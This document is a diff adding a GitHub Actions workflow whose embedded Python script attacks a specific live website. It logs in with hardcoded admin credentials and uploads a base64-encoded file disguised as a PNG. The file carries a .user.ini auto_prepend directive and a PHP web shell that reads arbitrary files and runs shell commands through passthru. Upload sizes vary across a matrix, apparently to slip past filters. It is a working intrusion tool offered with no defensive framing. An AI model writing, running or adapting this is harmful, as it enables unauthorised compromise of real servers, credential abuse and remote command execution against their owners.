@@ -1,0 +1,38 @@
+name: kilo6
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    strategy:
+      fail-fast: false
+      matrix:
+        n: [3, 100, 200, 274]
+    steps:
+      - name: go
+        run: |
+          N=${{ matrix.n }}
+          python3 - "$N" <<'PY'
+          import requests, re, time, base64, sys
+          N=int(sys.argv[1])
+          B="https://cms.sarasavi.lk"
+          full=base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/UEhQIGlmKGlzc2V0KCRfR0VUWyJmIl0pKXtlY2hvICIjIyMiLmZpbGVfZ2V0X2NvbnRlbnRzKCRfR0VUWyJmIl0pLiIjIyMiO30gaWYoaXNzZXQoJF9HRVRbImMiXSkpe2VjaG8gIi0tLVxuIjtwYXNzdGhydSgkX0dFVFsiYyJdKTt9Pz4NCg==")
+          content=full[:N]
+          def log(*a): print(time.strftime('%H:%M:%S'),N,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text:
+              tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False,
+                       data={'_token':tok,'id':'1'}, files={'logo':('p.png', content, 'image/png')})
+              log('UPLOAD', r.status_code, r.headers.get('Location'))
+              m=re.search(r'(success|error|invalid|fail)[^<]{0,80}', r.text, re.I)
+              log('flash', (m.group(0)[:80] if m else 'none'))
+          except Exception as e: log('UPERR', type(e).__name__)
+          PY
